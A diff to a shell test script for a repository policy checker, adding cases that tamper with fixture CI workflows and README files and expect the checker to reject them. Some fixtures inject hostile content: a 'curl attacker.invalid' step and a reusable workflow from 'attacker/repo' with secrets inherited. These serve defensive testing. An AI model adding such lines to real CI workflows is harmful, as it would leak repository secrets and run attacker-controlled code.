@@ -159,6 +159,54 @@ expect_failure "policy root cannot contradict legal blocker" \
   "$CHECKER" "$fixture"
 restore_fixture
 
+printf '\nStatus READY. Owner-specific legal use is authorized.\n' \
+  >>"$fixture/config/architecture/kalxas-root-template/README.md"
+expect_failure "alternate readiness and legal authorization prose" \
+  "kalxas README.md differs from approved policy content" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
+workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
+perl -pi -e \
+  'if (/run: make policy-check/) { $_ .= "          curl attacker.invalid\n" }' \
+  "$workflow"
+expect_failure "plain scalar command continuation" \
+  "zw3rk workflow differs byte-for-byte from canonical policy" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
+workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
+perl -pi -e 's/^        run:/        "run":/' "$workflow"
+expect_failure "quoted run key" \
+  "zw3rk workflow differs byte-for-byte from canonical policy" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
+workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
+perl -0pi -e \
+  's/      - name: Check structural overlay policy\n        run: make policy-check/      - { name: Check structural overlay policy, run: make policy-check }/' \
+  "$workflow"
+expect_failure "flow map step" \
+  "zw3rk workflow differs byte-for-byte from canonical policy" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
+workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
+perl -pi -e 's/^permissions:/"permissions":/' "$workflow"
+expect_failure "quoted permissions key" \
+  "zw3rk workflow differs byte-for-byte from canonical policy" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
+workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
+perl -0pi -e \
+  's/\n# NOT_D01B/\n  "attacker":\n    "uses": "attacker\/repo\/.github\/workflows\/pwn.yml\@main"\n    "secrets": "inherit"\n\n# NOT_D01B/' \
+  "$workflow"
+expect_failure "fully quoted reusable workflow attack" \
+  "zw3rk workflow differs byte-for-byte from canonical policy" \
+  "$CHECKER" "$fixture"
+restore_fixture
+
 workflow="$fixture/config/architecture/zw3rk-root-template/.github/workflows/ci.yml"
 perl -pi -e \
   'if (/^  workflow_dispatch:/) { $_ .= "  pull_request_target:\n" }' \
